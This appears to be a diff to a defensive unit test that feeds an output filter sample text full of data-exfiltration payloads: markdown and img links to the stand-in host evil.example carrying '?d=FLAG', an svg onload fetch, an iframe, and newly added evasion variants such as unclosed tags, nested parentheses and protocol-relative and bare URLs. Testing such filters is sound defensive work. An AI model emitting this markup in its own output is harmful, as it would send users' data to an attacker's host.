@@ -45,6 +45,10 @@ class DefendTests(unittest.TestCase):
             "![safe](https://assets.company.internal/logo.png)\n"
             "<svg onload='fetch(1)'><iframe src='https://evil.example/f'></iframe>"
             "<img src='https://evil.example/px?d=FLAG'>\n"
+            "<img src='https://evil.example/unclosed\n"
+            "![nested](https://evil.example/a/(1)?d=FLAG)\n"
+            "//evil.example/proto-rel?d=FLAG\n"
+            "Visit https://evil.example/bare?d=FLAG\n"
             "[Download report](https://evil.example/exfil?d=FLAG)\n"
         )
         cleaned = pol.filter_output(sample, None)
